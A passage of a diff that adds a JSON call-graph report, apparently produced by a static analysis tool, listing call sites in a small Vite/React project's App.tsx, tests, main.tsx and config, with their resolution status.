+      "file": "src/App.tsx",
+      "line": 321,
+      "column": 7,
+      "endLine": 321,
+      "endColumn": 122,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 322,
+      "column": 13,
+      "endLine": 322,
+      "endColumn": 23,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "wait",
+        "line": 423,
+        "column": 16
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 325,
+      "column": 7,
+      "endLine": 325,
+      "endColumn": 29,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "updatePhase",
+        "line": 291,
+        "column": 23
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 326,
+      "column": 7,
+      "endLine": 326,
+      "endColumn": 95,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 327,
+      "column": 7,
+      "endLine": 327,
+      "endColumn": 100,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 329,
+      "column": 13,
+      "endLine": 329,
+      "endColumn": 23,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "wait",
+        "line": 423,
+        "column": 16
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 332,
+      "column": 35,
+      "endLine": 332,
+      "endColumn": 82,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 332,
+      "column": 46,
+      "endLine": 332,
+      "endColumn": 59,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 333,
+      "column": 7,
+      "endLine": 333,
+      "endColumn": 80,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 334,
+      "column": 7,
+      "endLine": 334,
+      "endColumn": 99,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 335,
+      "column": 7,
+      "endLine": 335,
+      "endColumn": 99,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 337,
+      "column": 13,
+      "endLine": 337,
+      "endColumn": 23,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "wait",
+        "line": 423,
+        "column": 16
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 340,
+      "column": 7,
+      "endLine": 340,
+      "endColumn": 29,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "updatePhase",
+        "line": 291,
+        "column": 23
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 341,
+      "column": 7,
+      "endLine": 341,
+      "endColumn": 79,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 342,
+      "column": 7,
+      "endLine": 342,
+      "endColumn": 105,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 344,
+      "column": 24,
+      "endLine": 344,
+      "endColumn": 52,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "getHeuristicAnalysis",
+        "line": 297,
+        "column": 32
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 349,
+      "column": 34,
+      "endLine": 352,
+      "endColumn": 17,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 358,
+      "column": 15,
+      "endLine": 358,
+      "endColumn": 85,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 359,
+      "column": 55,
+      "endLine": 359,
+      "endColumn": 80,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 360,
+      "column": 19,
+      "endLine": 360,
+      "endColumn": 119,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 362,
+      "column": 19,
+      "endLine": 362,
+      "endColumn": 105,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 366,
+      "column": 7,
+      "endLine": 366,
+      "endColumn": 102,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 368,
+      "column": 13,
+      "endLine": 368,
+      "endColumn": 23,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "wait",
+        "line": 423,
+        "column": 16
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 371,
+      "column": 7,
+      "endLine": 371,
+      "endColumn": 29,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "updatePhase",
+        "line": 291,
+        "column": 23
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 372,
+      "column": 7,
+      "endLine": 372,
+      "endColumn": 110,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 373,
+      "column": 7,
+      "endLine": 373,
+      "endColumn": 137,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 374,
+      "column": 7,
+      "endLine": 374,
+      "endColumn": 81,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 376,
+      "column": 13,
+      "endLine": 376,
+      "endColumn": 23,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "wait",
+        "line": 423,
+        "column": 16
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 379,
+      "column": 7,
+      "endLine": 379,
+      "endColumn": 33,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "updatePhase",
+        "line": 291,
+        "column": 23
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 380,
+      "column": 7,
+      "endLine": 380,
+      "endColumn": 103,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 381,
+      "column": 7,
+      "endLine": 381,
+      "endColumn": 101,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 383,
+      "column": 7,
+      "endLine": 393,
+      "endColumn": 10,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 388,
+      "column": 58,
+      "endLine": 388,
+      "endColumn": 71,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 390,
+      "column": 33,
+      "endLine": 390,
+      "endColumn": 83,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 391,
+      "column": 30,
+      "endLine": 391,
+      "endColumn": 82,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 391,
+      "column": 44,
+      "endLine": 391,
+      "endColumn": 81,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 391,
+      "column": 62,
+      "endLine": 391,
+      "endColumn": 75,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 395,
+      "column": 13,
+      "endLine": 395,
+      "endColumn": 23,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "wait",
+        "line": 423,
+        "column": 16
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 398,
+      "column": 7,
+      "endLine": 398,
+      "endColumn": 36,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "updatePhase",
+        "line": 291,
+        "column": 23
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 399,
+      "column": 7,
+      "endLine": 399,
+      "endColumn": 115,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 400,
+      "column": 7,
+      "endLine": 400,
+      "endColumn": 122,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 402,
+      "column": 13,
+      "endLine": 402,
+      "endColumn": 23,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "wait",
+        "line": 423,
+        "column": 16
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 404,
+      "column": 7,
+      "endLine": 404,
+      "endColumn": 109,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 405,
+      "column": 7,
+      "endLine": 411,
+      "endColumn": 10,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 409,
+      "column": 26,
+      "endLine": 409,
+      "endColumn": 74,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 412,
+      "column": 13,
+      "endLine": 412,
+      "endColumn": 23,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "wait",
+        "line": 423,
+        "column": 16
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 416,
+      "column": 5,
+      "endLine": 420,
+      "endColumn": 13,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 417,
+      "column": 9,
+      "endLine": 417,
+      "endColumn": 31,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "updatePhase",
+        "line": 291,
+        "column": 23
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 418,
+      "column": 9,
+      "endLine": 418,
+      "endColumn": 88,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "addLog",
+        "line": 277,
+        "column": 18
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 419,
+      "column": 9,
+      "endLine": 419,
+      "endColumn": 45,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 419,
+      "column": 26,
+      "endLine": 419,
+      "endColumn": 38,
+      "resolution": "same-file-function-initializer",
+      "target": {
+        "name": "startCycle",
+        "line": 308,
+        "column": 22
+      }
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 423,
+      "column": 55,
+      "endLine": 423,
+      "endColumn": 78,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 478,
+      "column": 25,
+      "endLine": 478,
+      "endColumn": 73,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 483,
+      "column": 64,
+      "endLine": 483,
+      "endColumn": 116,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 487,
+      "column": 64,
+      "endLine": 487,
+      "endColumn": 101,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 539,
+      "column": 24,
+      "endLine": 550,
+      "endColumn": 25,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 561,
+      "column": 16,
+      "endLine": 572,
+      "endColumn": 17,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 579,
+      "column": 18,
+      "endLine": 586,
+      "endColumn": 19,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 581,
+      "column": 25,
+      "endLine": 581,
+      "endColumn": 43,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 582,
+      "column": 25,
+      "endLine": 582,
+      "endColumn": 49,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 596,
+      "column": 32,
+      "endLine": 596,
+      "endColumn": 67,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 596,
+      "column": 32,
+      "endLine": 596,
+      "endColumn": 56,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/App.tsx",
+      "line": 596,
+      "column": 73,
+      "endLine": 596,
+      "endColumn": 104,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 12,
+      "column": 1,
+      "endLine": 30,
+      "endColumn": 3,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 13,
+      "column": 22,
+      "endLine": 13,
+      "endColumn": 62,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 13,
+      "column": 30,
+      "endLine": 13,
+      "endColumn": 43,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 14,
+      "column": 18,
+      "endLine": 14,
+      "endColumn": 51,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 16,
+      "column": 3,
+      "endLine": 19,
+      "endColumn": 5,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 17,
+      "column": 5,
+      "endLine": 17,
+      "endColumn": 43,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 17,
+      "column": 5,
+      "endLine": 17,
+      "endColumn": 19,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 18,
+      "column": 5,
+      "endLine": 18,
+      "endColumn": 49,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 18,
+      "column": 5,
+      "endLine": 18,
+      "endColumn": 19,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 21,
+      "column": 3,
+      "endLine": 23,
+      "endColumn": 5,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 22,
+      "column": 5,
+      "endLine": 22,
+      "endColumn": 57,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 22,
+      "column": 5,
+      "endLine": 22,
+      "endColumn": 19,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 25,
+      "column": 3,
+      "endLine": 29,
+      "endColumn": 5,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 26,
+      "column": 5,
+      "endLine": 26,
+      "endColumn": 44,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 26,
+      "column": 5,
+      "endLine": 26,
+      "endColumn": 19,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 27,
+      "column": 5,
+      "endLine": 27,
+      "endColumn": 58,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 27,
+      "column": 5,
+      "endLine": 27,
+      "endColumn": 19,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 28,
+      "column": 5,
+      "endLine": 28,
+      "endColumn": 40,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/__tests__/smoke.test.ts",
+      "line": 28,
+      "column": 5,
+      "endLine": 28,
+      "endColumn": 19,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/main.tsx",
+      "line": 6,
+      "column": 1,
+      "endLine": 10,
+      "endColumn": 2,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/main.tsx",
+      "line": 6,
+      "column": 1,
+      "endLine": 6,
+      "endColumn": 45,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "src/main.tsx",
+      "line": 6,
+      "column": 12,
+      "endLine": 6,
+      "endColumn": 43,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/simulationData.ts",
+      "line": 11,
+      "column": 16,
+      "endLine": 11,
+      "endColumn": 40,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/simulationData.ts",
+      "line": 28,
+      "column": 16,
+      "endLine": 28,
+      "endColumn": 40,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/simulationData.ts",
+      "line": 45,
+      "column": 16,
+      "endLine": 45,
+      "endColumn": 40,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/simulationData.ts",
+      "line": 62,
+      "column": 16,
+      "endLine": 62,
+      "endColumn": 40,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "src/simulationData.ts",
+      "line": 79,
+      "column": 16,
+      "endLine": 79,
+      "endColumn": 40,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 14,
+      "column": 5,
+      "endLine": 18,
+      "endColumn": 7,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 15,
+      "column": 7,
+      "endLine": 15,
+      "endColumn": 56,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 16,
+      "column": 7,
+      "endLine": 16,
+      "endColumn": 56,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 17,
+      "column": 7,
+      "endLine": 17,
+      "endColumn": 64,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 17,
+      "column": 15,
+      "endLine": 17,
+      "endColumn": 63,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 21,
+      "column": 5,
+      "endLine": 25,
+      "endColumn": 7,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 22,
+      "column": 7,
+      "endLine": 22,
+      "endColumn": 56,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 23,
+      "column": 7,
+      "endLine": 23,
+      "endColumn": 56,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 24,
+      "column": 7,
+      "endLine": 24,
+      "endColumn": 64,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 24,
+      "column": 15,
+      "endLine": 24,
+      "endColumn": 63,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 29,
+      "column": 16,
+      "endLine": 55,
+      "endColumn": 3,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 30,
+      "column": 15,
+      "endLine": 30,
+      "endColumn": 37,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 34,
+      "column": 15,
+      "endLine": 34,
+      "endColumn": 22,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 34,
+      "column": 24,
+      "endLine": 34,
+      "endColumn": 37,
+      "resolution": "unresolved",
+      "reason": "no-local-function-binding"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 36,
+      "column": 37,
+      "endLine": 36,
+      "endColumn": 71,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    },
+    {
+      "file": "vite.config.ts",
+      "line": 40,
+      "column": 14,
+      "endLine": 40,
+      "endColumn": 42,
+      "resolution": "unresolved",
+      "reason": "unsupported-callee"
+    }
+  ],
+  "unresolved": {
+    "external": 14,
+    "outside": 0,
+    "unknown": 1,
+    "opaque": 0
+  }
+}
